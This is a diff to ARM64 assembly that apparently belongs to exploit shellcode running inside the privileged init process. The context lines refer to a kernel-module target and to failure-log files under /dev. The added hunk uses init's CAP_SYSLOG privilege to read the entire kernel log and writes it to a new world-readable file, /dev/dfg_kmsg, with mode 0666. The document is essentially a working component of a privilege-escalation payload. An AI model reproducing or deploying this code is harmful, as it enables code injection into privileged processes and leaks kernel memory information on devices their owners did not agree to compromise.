@@ -38,6 +38,8 @@ m_execfail:
     .asciz "/dev/dfg_xe"
 err_file:
     .asciz "/dev/dfg_err"
+kmsg_file:
+    .asciz "/dev/dfg_kmsg"
     .global libcxx_ko_target_off
 libcxx_ko_target_off:
     .int ko_target - libcxx_data
@@ -77,6 +79,42 @@ libcxx_start:
 
     // return if fail to open (file exist)
     tbnz    w0, #31, return
+
+    // ---- dump kernel log to /dev/dfg_kmsg (init has CAP_SYSLOG+syslog_read) ----
+    mov     x0, xzr
+    movl    x1, 0x20000
+    mov     w2, #3              // PROT_READ|PROT_WRITE
+    mov     w3, #0x22           // MAP_PRIVATE|MAP_ANONYMOUS
+    mov     x4, #-1
+    mov     x5, xzr
+    mov     x8, #SYS_mmap
+    svc     0
+    tbnz    w0, #31, kmsg_done
+    mov     x10, x0             // buffer
+    mov     x0, #3              // SYSLOG_ACTION_READ_ALL
+    mov     x1, x10
+    movl    x2, 0x20000
+    mov     x8, #116            // __NR_syslog
+    svc     0
+    tbnz    w0, #31, kmsg_done
+    mov     x11, x0             // length
+    mov     x0, -100
+    adr     x1, kmsg_file
+    movl    x2, (O_CREAT|O_WRONLY|O_TRUNC|O_CLOEXEC)
+    movl    x3, 0666
+    mov     x8, #SYS_openat
+    svc     0
+    tbnz    w0, #31, kmsg_done
+    mov     x12, x0
+    mov     x0, x12
+    mov     x1, x10
+    mov     x2, x11
+    mov     x8, #SYS_write
+    svc     0
+    mov     x0, x12
+    mov     x8, #SYS_close
+    svc     0
+kmsg_done:
 
     sub     sp, sp, 16
 
